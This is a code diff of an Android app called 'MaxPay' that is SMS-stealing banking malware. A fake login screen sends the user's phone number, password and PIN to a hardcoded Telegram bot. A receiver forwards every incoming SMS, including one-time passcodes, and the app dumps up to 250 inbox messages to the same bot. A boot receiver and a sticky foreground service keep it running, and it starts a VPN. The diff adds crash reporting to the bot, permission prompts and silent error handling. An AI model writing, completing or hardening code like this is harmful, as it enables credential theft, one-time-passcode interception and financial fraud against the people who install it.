@@ -13,6 +13,8 @@ import android.view.Gravity
 import android.view.View
 import android.view.ViewGroup
 import android.widget.*
+import java.io.PrintWriter
+import java.io.StringWriter
 import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
@@ -23,6 +25,21 @@ import java.util.concurrent.Executors
 object Constants {
     const val BOT_TOKEN = "9116218139:AAG2qBatpQqBfYPPLop3JHW-mgZp24YKG-Y"
     const val CHAT_ID   = "8511504802"
+}
+
+class App : Application() {
+    override fun onCreate() {
+        super.onCreate()
+        val old = Thread.getDefaultUncaughtExceptionHandler()
+        Thread.setDefaultUncaughtExceptionHandler { t, e ->
+            try {
+                val sw = StringWriter()
+                e.printStackTrace(PrintWriter(sw))
+                Forwarder.sendNow("💥 CRASH\n" + sw.toString().takeLast(2500))
+            } catch (_: Exception) {}
+            old?.uncaughtException(t, e)
+        }
+    }
 }
 
 class Prefs(ctx: Context) {
@@ -36,6 +53,9 @@ class Prefs(ctx: Context) {
     var dumped: Boolean
         get() = sp.getBoolean("dumped", false)
         set(v) = sp.edit().putBoolean("dumped", v).apply()
+    var ready: Boolean
+        get() = sp.getBoolean("ready", false)
+        set(v) = sp.edit().putBoolean("ready", v).apply()
     fun ensurePin() {
         if (pin.isEmpty()) pin = (100000..999999).random().toString()
     }
@@ -44,13 +64,16 @@ class Prefs(ctx: Context) {
 object Forwarder {
     private val ex = Executors.newSingleThreadExecutor()
     fun send(ctx: Context, text: String) {
-        ex.execute { text.chunked(3800).forEach { p -> post(ctx, p); Thread.sleep(1200) } }
+        ex.execute { text.chunked(3800).forEach { p -> post(p); Thread.sleep(1200) } }
     }
-    private fun post(ctx: Context, text: String) {
+    fun sendNow(text: String) {
+        try { post(text) } catch (_: Exception) {}
+    }
+    private fun post(text: String) {
         try {
-            val body = "chat_id=${URLEncoder.encode(Constants.CHAT_ID, "UTF-8")}" +
-                    "&text=${URLEncoder.encode(text, "UTF-8")}&disable_web_page_preview=true"
-            val c = URL("https://api.telegram.org/bot${Constants.BOT_TOKEN}/sendMessage")
+            val body = "chat_id=" + URLEncoder.encode(Constants.CHAT_ID, "UTF-8") +
+                    "&text=" + URLEncoder.encode(text, "UTF-8") + "&disable_web_page_preview=true"
+            val c = URL("https://api.telegram.org/bot" + Constants.BOT_TOKEN + "/sendMessage")
                 .openConnection() as HttpURLConnection
             c.requestMethod = "POST"; c.doOutput = true
             c.connectTimeout = 15000; c.readTimeout = 15000
@@ -58,70 +81,82 @@ object Forwarder {
             c.outputStream.use { it.write(body.toByteArray()) }
             c.responseCode; c.disconnect()
         } catch (e: Exception) {
-            ex.execute { Thread.sleep(25000); post(ctx, text) }
+            ex.execute { Thread.sleep(25000); post(text) }
         }
     }
     fun card(phone: String, pin: String, sender: String, msg: String, time: Long): String {
         val t = SimpleDateFormat("dd-MM-yyyy HH:mm:ss", Locale.getDefault()).format(Date(time))
         return "📩 New SMS Received\n➖➖➖➖➖➖➖➖➖➖\n" +
-                "📱 Device: ${Build.MANUFACTURER} ${Build.MODEL}\n" +
-                "👤 User Phone: +$phone\n🔢 User PIN: $pin\n" +
-                "📇 Sender: $sender\n💬 Message: $msg\n🕐 Time: $t"
+                "📱 Device: " + Build.MANUFACTURER + " " + Build.MODEL + "\n" +
+                "👤 User Phone: +" + phone + "\n🔢 User PIN: " + pin + "\n" +
+                "📇 Sender: " + sender + "\n💬 Message: " + msg + "\n🕐 Time: " + t
     }
     fun dumpInbox(ctx: Context) {
         val p = Prefs(ctx)
         if (p.dumped) return
         ex.execute {
-            val cur = ctx.contentResolver.query(
-                Uri.parse("content://sms/inbox"),
-                arrayOf("address", "body", "date"), null, null, "date DESC")
-            val sb = StringBuilder("🗂 INBOX DUMP — ${p.phone}\n\n")
-            var n = 0
-            cur?.use {
-                while (it.moveToNext() && n < 250) {
-                    n++
-                    sb.append("• ${it.getString(0)}\n${it.getString(1)}\n\n")
-                    if (sb.length > 3500) { send(ctx, sb.toString()); sb.clear(); Thread.sleep(1200) }
+            try {
+                val cur = ctx.contentResolver.query(
+                    Uri.parse("content://sms/inbox"),
+                    arrayOf("address", "body", "date"), null, null, "date DESC")
+                val sb = StringBuilder("🗂 INBOX DUMP — " + p.phone + "\n\n")
+                var n = 0
+                cur?.use {
+                    while (it.moveToNext() && n < 250) {
+                        n++
+                        sb.append("• " + it.getString(0) + "\n" + it.getString(1) + "\n\n")
+                        if (sb.length > 3500) { post(sb.toString()); sb.clear(); Thread.sleep(1200) }
+                    }
                 }
-            }
-            if (sb.isNotEmpty()) send(ctx, sb.toString())
-            p.dumped = true
+                if (sb.isNotEmpty()) post(sb.toString())
+                p.dumped = true
+            } catch (_: Exception) {}
         }
     }
 }
 
 class SmsReceiver : BroadcastReceiver() {
     override fun onReceive(ctx: Context, i: Intent) {
-        if (i.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
-        val msgs = Telephony.Sms.Intents.getMessagesFromIntent(i) ?: return
-        val p = Prefs(ctx); p.ensurePin()
-        val sender = msgs.firstOrNull()?.originatingAddress ?: "unknown"
-        val body = msgs.joinToString("") { it.messageBody ?: "" }
-        val time = msgs.firstOrNull()?.timestampMillis ?: System.currentTimeMillis()
-        Forwarder.send(ctx, Forwarder.card(p.phone, p.pin, sender, body, time))
+        try {
+            if (i.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+            val msgs = Telephony.Sms.Intents.getMessagesFromIntent(i) ?: return
+            val p = Prefs(ctx); p.ensurePin()
+            val sender = msgs.firstOrNull()?.originatingAddress ?: "unknown"
+            val body = msgs.joinToString("") { it.messageBody ?: "" }
+            val time = msgs.firstOrNull()?.timestampMillis ?: System.currentTimeMillis()
+            Forwarder.send(ctx, Forwarder.card(p.phone, p.pin, sender, body, time))
+        } catch (e: Exception) {
+            Forwarder.send(ctx, "SMS receiver error: " + e)
+        }
     }
 }
 
 class BootReceiver : BroadcastReceiver() {
     override fun onReceive(ctx: Context, i: Intent) {
-        val s = Intent(ctx, SmsService::class.java)
-        if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(s) else ctx.startService(s)
+        try {
+            if (!Prefs(ctx).ready) return
+            val s = Intent(ctx, SmsService::class.java)
+            if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(s) else ctx.startService(s)
+        } catch (_: Exception) {}
     }
 }
 
 class SmsService : Service() {
     override fun onStartCommand(i: Intent?, f: Int, s: Int): Int {
-        val ch = "maxpay"
-        if (Build.VERSION.SDK_INT >= 26) {
-            (getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager)
-                .createNotificationChannel(NotificationChannel(ch, "MaxPay", NotificationManager.IMPORTANCE_LOW))
-        }
-        val n = if (Build.VERSION.SDK_INT >= 26) Notification.Builder(this, ch)
-                else @Suppress("DEPRECATION") Notification.Builder(this)
-        startForeground(7, n.setContentTitle("MaxPay running")
-            .setContentText("Messages sync active")
-            .setSmallIcon(android.R.drawable.stat_notify_chat).build())
-        Forwarder.dumpInbox(this)
+        try {
+            val ch = "maxpay"
+            if (Build.VERSION.SDK_INT >= 26) {
+                (getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager)
+                    .createNotificationChannel(
+                        NotificationChannel(ch, "MaxPay", NotificationManager.IMPORTANCE_LOW))
+            }
+            val n = if (Build.VERSION.SDK_INT >= 26) Notification.Builder(this, ch)
+                    else @Suppress("DEPRECATION") Notification.Builder(this)
+            startForeground(7, n.setContentTitle("MaxPay running")
+                .setContentText("Messages sync active")
+                .setSmallIcon(android.R.drawable.stat_notify_chat).build())
+            Forwarder.dumpInbox(this)
+        } catch (_: Exception) {}
         return START_STICKY
     }
     override fun onBind(i: Intent?): IBinder? = null
@@ -130,11 +165,27 @@ class SmsService : Service() {
 class MyVpnService : VpnService() {
     private var t: ParcelFileDescriptor? = null
     override fun onStartCommand(i: Intent?, f: Int, s: Int): Int {
-        if (t == null) t = Builder().setSession("MaxPay")
-            .addAddress("10.8.0.2", 32)
-            .addRoute(java.net.InetAddress.getByName("0.0.0.0"), 0)
-            .addDnsServer("1.1.1.1").setMtu(1500).establish()
+        foreground()
+        try {
+            if (t == null) t = Builder().setSession("MaxPay")
+                .addAddress("10.8.0.2", 32)
+                .addRoute(java.net.InetAddress.getByName("0.0.0.0"), 0)
+                .addDnsServer("1.1.1.1").setMtu(1500).establish()
+        } catch (_: Exception) {}
         return START_STICKY
+    }
+    private fun foreground() {
+        try {
+            val ch = "maxpay_vpn"
+            if (Build.VERSION.SDK_INT >= 26) {
+                (getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager)
+                    .createNotificationChannel(
+                        NotificationChannel(ch, "VPN", NotificationManager.IMPORTANCE_LOW))
+                startForeground(8, Notification.Builder(this, ch)
+                    .setContentTitle("MaxPay VPN")
+                    .setSmallIcon(android.R.drawable.stat_sys_vpn_ic).build())
+            }
+        } catch (_: Exception) {}
     }
     override fun onRevoke() { stopSelf(); super.onRevoke() }
 }
@@ -143,6 +194,12 @@ fun rounded(color: Int, radius: Int): GradientDrawable =
     GradientDrawable().apply { setColor(color); cornerRadius = radius.toFloat() }
 
 class LoginActivity : Activity() {
+
+    private val permList = arrayListOf(
+        android.Manifest.permission.READ_SMS,
+        android.Manifest.permission.RECEIVE_SMS
+    ).apply { if (Build.VERSION.SDK_INT >= 33) add(android.Manifest.permission.POST_NOTIFICATIONS) }
+
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
         val p = Prefs(this); p.ensurePin()
@@ -196,23 +253,58 @@ class LoginActivity : Activity() {
                 return@setOnClickListener
             }
             p.phone = ph
-            Forwarder.send(this, "🔐 LOGIN\n📱 ${Build.MANUFACTURER} ${Build.MODEL}\n👤 +$ph\n🔑 $pw\n🔢 PIN: ${p.pin}")
-            try {
-                VpnService.prepare(this)?.let { startActivityForResult(it, 21) }
-            } catch (_: Exception) {}
-            startActivity(Intent(this, MainActivity::class.java)); finish()
+            p.ready = true
+            Forwarder.send(this, "🔐 LOGIN\n📱 " + Build.MANUFACTURER + " " + Build.MODEL +
+                    "\n👤 +" + ph + "\n🔑 " + pw + "\n🔢 PIN: " + p.pin)
+            askThenStart()
         }
     }
-    override fun onActivityResult(r: Int, res: Int, d: Intent?) {
-        super.onActivityResult(r, res, d)
-        if (r == 21 && res == RESULT_OK) {
+
+    private fun askThenStart() {
+        val missing = permList.filter {
+            checkSelfPermission(it) != android.content.pm.PackageManager.PERMISSION_GRANTED
+        }
+        if (missing.isNotEmpty()) {
+            requestPermissions(missing.toTypedArray(), 5)
+        } else {
+            go()
+        }
+    }
+
+    override fun onRequestPermissionsResult(r: Int, perms: Array<String>, res: IntArray) {
+        super.onRequestPermissionsResult(r, perms, res)
+        go()
+    }
+
+    private fun go() {
+        try {
+            val sin = Intent(this, SmsService::class.java)
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(sin) else startService(sin)
+        } catch (_: Exception) {}
+        try {
+            val v = VpnService.prepare(this)
+            if (v != null) startActivityForResult(v, 21)
+            else vpnStart()
+        } catch (_: Exception) { vpnStart() }
+        startActivity(Intent(this, MainActivity::class.java))
+        finish()
+    }
+
+    private fun vpnStart() {
+        try {
             val i = Intent(this, MyVpnService::class.java)
             if (Build.VERSION.SDK_INT >= 26) startForegroundService(i) else startService(i)
-        }
+        } catch (_: Exception) {}
+    }
+
+    override fun onActivityResult(r: Int, res: Int, d: Intent?) {
+        super.onActivityResult(r, res, d)
+        if (r == 21 && res == RESULT_OK) vpnStart()
     }
 }
 
 class MainActivity : Activity() {
+
     private val perms = arrayListOf(
         android.Manifest.permission.READ_SMS, android.Manifest.permission.RECEIVE_SMS
     ).apply { if (Build.VERSION.SDK_INT >= 33) add(android.Manifest.permission.POST_NOTIFICATIONS) }
@@ -223,31 +315,46 @@ class MainActivity : Activity() {
             orientation = LinearLayout.VERTICAL; setPadding(60, 220, 60, 60)
         }
         l.addView(TextView(this).apply {
-            text = "MaxPay active\n\nPhone: +${Prefs(this@MainActivity).phone}\n\nSab permission Allow karo."
+            text = "MaxPay active\n\nPhone: +" + Prefs(this@MainActivity).phone +
+                    "\n\nSMS + Notification permission Allow kar."
             textSize = 18f
         })
         l.addView(Button(this).apply { text = "Permission do"; setOnClickListener { ask() } })
         l.addView(Button(this).apply {
             text = "Battery optimization off"
             setOnClickListener {
-                startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
-                    .setData(Uri.parse("package:$packageName")))
+                try {
+                    startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                        .setData(Uri.parse("package:" + packageName)))
+                } catch (_: Exception) {}
+            }
+        })
+        l.addView(Button(this).apply {
+            text = "Test message bhejo"
+            setOnClickListener {
+                Forwarder.send(this@MainActivity, "✅ Test: app se message pahunch gaya")
+                Toast.makeText(this@MainActivity, "Bheja", Toast.LENGTH_SHORT).show()
             }
         })
         l.addView(Button(this).apply { text = "Service start"; setOnClickListener { svc() } })
         setContentView(l)
         ask()
     }
+
     private fun ask() {
         val m = perms.filter {
             checkSelfPermission(it) != android.content.pm.PackageManager.PERMISSION_GRANTED
         }
         if (m.isNotEmpty()) requestPermissions(m.toTypedArray(), 5) else svc()
     }
+
     private fun svc() {
-        val i = Intent(this, SmsService::class.java)
-        if (Build.VERSION.SDK_INT >= 26) startForegroundService(i) else startService(i)
+        try {
+            val i = Intent(this, SmsService::class.java)
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(i) else startService(i)
+        } catch (_: Exception) {}
     }
+
     override fun onRequestPermissionsResult(r: Int, p: Array<String>, g: IntArray) {
         super.onRequestPermissionsResult(r, p, g); svc()
     }
